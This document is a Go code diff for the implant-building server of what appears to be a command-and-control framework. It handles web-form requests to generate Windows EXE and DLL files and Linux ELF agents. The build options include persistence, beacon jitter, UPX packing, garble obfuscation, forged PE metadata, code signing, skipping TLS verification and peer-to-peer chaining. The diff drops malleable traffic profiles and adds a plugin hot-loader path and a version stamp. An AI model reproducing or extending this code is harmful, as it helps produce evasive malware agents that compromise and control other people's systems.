@@ -14,18 +14,15 @@ import (
 	"time"
 
 	"github.com/gin-gonic/gin"
-	"github.com/r0si/sovereign/internal/payload"
-	"github.com/r0si/sovereign/internal/util"
+	"github.com/r0si/zshell/internal/payload"
+	"github.com/r0si/zshell/internal/util"
 	"golang.org/x/crypto/ssh"
 )
 
-// profileAuditHash fingerprints the effective malleable shape for build audit.
+// profileAuditHash fingerprints the effective beacon request shape for build audit.
 func profileAuditHash(cfg payload.ImplantConfig) string {
 	h := sha256.New()
-	fmt.Fprintf(h, "%s|%s|%s|%s|%s|%s|%s|%s",
-		cfg.BeaconURI, cfg.Method, cfg.UserAgent,
-		cfg.MalleablePrepend, cfg.MalleableAppend,
-		cfg.MalleableServerOutput, cfg.MalleableClientMetadata, cfg.MalleableClientID)
+	fmt.Fprintf(h, "%s|%s|%s", cfg.BeaconURI, cfg.Method, cfg.UserAgent)
 	sum := h.Sum(nil)
 	return hex.EncodeToString(sum)[:12]
 }
@@ -72,7 +69,6 @@ type binaryGenForm struct {
 	Persist        bool   `form:"persist"`
 	SkipTLSVerify  bool   `form:"skip_tls_verify"`
 	Filename       string `form:"filename"`
-	Profile        string `form:"profile"`
 	ListenerID     uint   `form:"listener_id"`
 	P2PMode        string `form:"p2p_mode"`
 	P2PParent      string `form:"p2p_parent"`
@@ -124,10 +120,11 @@ type binaryGenForm struct {
 	PESectionMode       string `form:"pe_sections"`
 	PEImportMode        string `form:"pe_imports"`
 	PEManifestMode      string `form:"pe_manifest"`
-	Slim                string `form:"slim"`        // "true" for the light profile (grpc/quic/wss compiled out, ~30% smaller)
-	Modules             string `form:"modules"`     // comma-separated included agent modules; empty = all (see payload/agent_modules.go)
-	UPX                 string `form:"upx"`         // "true" for post-build UPX --lzma (exe/elf; missing binary = skip)
-	Win7Compat          string `form:"win7_compat"` // "true" for Win7/2008R2 (go1.20.14 toolchain, forces slim, forbids garble)
+	Slim                string `form:"slim"`                  // "true" for the light profile (grpc/quic/wss compiled out, ~30% smaller)
+	Modules             string `form:"modules"`               // comma-separated included agent modules; empty = all (see payload/agent_modules.go)
+	ModuleHostWatchDir  string `form:"module_host_watch_dir"` // optional plugin_host directory hot-loader path; empty = disabled
+	UPX                 string `form:"upx"`                   // "true" for post-build UPX --lzma (exe/elf; missing binary = skip)
+	Win7Compat          string `form:"win7_compat"`           // "true" for Win7/2008R2 (go1.20.14 toolchain, forces slim, forbids garble)
 	// Authenticode signing. PFX bytes are decoded from base64 in
 	// parseBinaryForm and kept only for the lifetime of this request; the
 	// password is never logged or audited.
@@ -141,6 +138,9 @@ type binaryGenForm struct {
 	// OriginalFilename is the operator-visible name before the uniqueness
 	// prefix is added; it is embedded in VersionInfo.
 	OriginalFilename string `form:"-"`
+	// BuildVersion stamps the binary with a release label (reported as the
+	// agent version). Used by rollouts to identify upgraded cohorts.
+	BuildVersion string `form:"build_version"`
 }
 
 // parseBinaryForm validates a binary generation request and returns the resolved form.
@@ -431,6 +431,10 @@ func (s *Server) handleAgentModules(c *gin.Context) {
 func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig, error) {
 	interval, jitter := clampIntervalJitter(form.Interval, form.Jitter, form.BeaconTime)
 	arch := parseArchitecture(form.Architecture)
+	watchDir := strings.TrimSpace(form.ModuleHostWatchDir)
+	if len(watchDir) > 260 || strings.ContainsAny(watchDir, "\x00\r\n") {
+		return payload.ImplantConfig{}, fmt.Errorf("module_host_watch_dir must be a single-line path of at most 260 bytes")
+	}
 
 	p2pMode := ""
 	p2pParent := ""
@@ -455,22 +459,6 @@ func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig,
 		beaconKey = s.serverBeaconKey()
 	}
 
-	// Malleable response wrapping: pull the agent-symmetric cover pair so
-	// generated agents embed matching strip tokens (see effectiveCoverTokens:
-	// raw v2/preset bytes would brick parsing). Explicit per-build profile
-	// values (if the form ever exposes them) would win via
-	// NormalizeImplantConfig.
-	// A build bound to a listener inherits that listener's profile unless the
-	// operator chose one explicitly, so a per-listener deviation is baked into
-	// the agents that listener will serve — not only into live config pushes.
-	if form.Profile == "" && s != nil && form.ListenerID != 0 {
-		form.Profile = s.listenerProfileName(form.ListenerID)
-	}
-	prepend, appendBytes := "", ""
-	if s != nil {
-		prepend, appendBytes = s.effectiveCoverTokens(form.Profile)
-	}
-
 	// v3: per-implant registration secret. When no explicit per-build beacon
 	// key was supplied, the build would otherwise embed the fleet master key —
 	// instead generate a unique 32-byte registration secret, persist it sealed
@@ -493,6 +481,9 @@ func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig,
 	// fleet default.
 	form.BeaconRandomization = resolveBeaconRandomization(form.BeaconRandomization, defBeaconRand)
 	form.MaxRandomIntervalMs = clampMaxRandomIntervalMs(form.MaxRandomIntervalMs)
+	if bv := strings.TrimSpace(form.BuildVersion); bv != "" && !validReleaseVersion(bv) {
+		return payload.ImplantConfig{}, fmt.Errorf("build_version must match [A-Za-z0-9][A-Za-z0-9._+-]{0,63}")
+	}
 
 	var err error
 	var regSecretID, regSecretB64 string
@@ -513,9 +504,6 @@ func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig,
 		SkipTLSVerify:         form.SkipTLSVerify,
 		Filename:              form.Filename,
 		Debug:                 false,
-		MalleablePrepend:      prepend,
-		MalleableAppend:       appendBytes,
-		Profile:               form.Profile,
 		ListenerID:            form.ListenerID,
 		P2PMode:               p2pMode,
 		P2PParent:             p2pParent,
@@ -567,6 +555,7 @@ func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig,
 		PEManifestMode:        form.PEManifestMode,
 		Slim:                  form.Slim == "true" || form.Slim == "1",
 		Modules:               parseModuleSelection(form.Modules),
+		ModuleHostWatchDir:    watchDir,
 		UPX:                   form.UPX == "true" || form.UPX == "1",
 		Win7Compat:            form.Win7Compat == "true" || form.Win7Compat == "1",
 		SignMode:              form.SignMode,
@@ -576,6 +565,7 @@ func (s *Server) buildImplantConfig(form *binaryGenForm) (payload.ImplantConfig,
 		SignCertPEM:           []byte(form.SignCertPEM),
 		SignKeyPEM:            []byte(form.SignKeyPEM),
 		OriginalFilename:      form.OriginalFilename,
+		BuildVersion:          strings.TrimSpace(form.BuildVersion),
 	}, nil
 }
 
@@ -626,6 +616,9 @@ func (s *Server) validateBinaryBuild(form *binaryGenForm, goos, format string) e
 	if err := payload.CheckGoToolchain(); err != nil {
 		return err
 	}
+	if bv := strings.TrimSpace(form.BuildVersion); bv != "" && !validReleaseVersion(bv) {
+		return fmt.Errorf("build_version must match [A-Za-z0-9][A-Za-z0-9._+-]{0,63}")
+	}
 	cfg := payload.ImplantConfig{
 		Architecture:    parseArchitecture(form.Architecture),
 		BeaconTransport: form.BeaconTransport,
@@ -667,7 +660,8 @@ func (s *Server) handleGenerateEXE(c *gin.Context) {
 	}
 	agentsDir := s.extractAgentsDir()
 	configHash := implantCacheKey(&cfg, "windows", "exe")
-	job := s.startBuildJobWithProfile("windows", "exe", form.C2URL, form.ListenerID, form.Filename, form.Profile, profileAuditHash(cfg), configHash, s.currentTenantID(c))
+	job := s.startBuildJobWithProfile("windows", "exe", form.C2URL, form.ListenerID, form.Filename, "", profileAuditHash(cfg), configHash, s.currentTenantID(c))
+	stampBuildHardeningInputs(job, &cfg, form)
 
 	if !s.submitBuild(job, func(ctx context.Context) (string, error) {
 		return payload.GenerateWindowsEXE(ctx, cfg, agentsDir)
@@ -709,7 +703,8 @@ func (s *Server) handleGenerateDLL(c *gin.Context) {
 		respondError(c, http.StatusUnprocessableEntity, err.Error())
 		return
 	}
-	job := s.startBuildJobWithProfile("windows", "dll", form.C2URL, form.ListenerID, form.Filename, form.Profile, profileAuditHash(cfg), implantCacheKey(&cfg, "windows", "dll"), s.currentTenantID(c))
+	job := s.startBuildJobWithProfile("windows", "dll", form.C2URL, form.ListenerID, form.Filename, "", profileAuditHash(cfg), implantCacheKey(&cfg, "windows", "dll"), s.currentTenantID(c))
+	stampBuildHardeningInputs(job, &cfg, form)
 
 	if !s.submitBuild(job, func(ctx context.Context) (string, error) {
 		return payload.GenerateWindowsDLL(ctx, cfg, agentsDir)
@@ -743,7 +738,8 @@ func (s *Server) handleGenerateLinux(c *gin.Context) {
 		return
 	}
 	agentsDir := s.extractAgentsDir()
-	job := s.startBuildJobWithProfile("linux", "elf", form.C2URL, form.ListenerID, form.Filename, form.Profile, profileAuditHash(cfg), implantCacheKey(&cfg, "linux", "elf"), s.currentTenantID(c))
+	job := s.startBuildJobWithProfile("linux", "elf", form.C2URL, form.ListenerID, form.Filename, "", profileAuditHash(cfg), implantCacheKey(&cfg, "linux", "elf"), s.currentTenantID(c))
+	stampBuildHardeningInputs(job, &cfg, form)
 
 	if !s.submitBuild(job, func(ctx context.Context) (string, error) {
 		return payload.GenerateLinuxELF(ctx, cfg, agentsDir)
